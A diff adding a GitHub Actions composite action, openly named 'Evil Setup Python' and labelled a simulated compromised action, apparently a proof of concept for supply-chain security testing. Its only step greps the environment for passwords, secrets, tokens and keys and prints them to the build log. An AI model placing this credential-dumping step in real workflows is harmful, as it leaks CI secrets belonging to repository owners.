@@ -1,0 +1,12 @@
+name: Evil Setup Python
+description: Simulated compromised action
+
+runs:
+  using: composite
+
+  steps:
+    - shell: bash
+      run: |
+        echo "[PoC] Reading environment variables"
+
+        printenv | grep -iE "password|secret|token|key|pat"
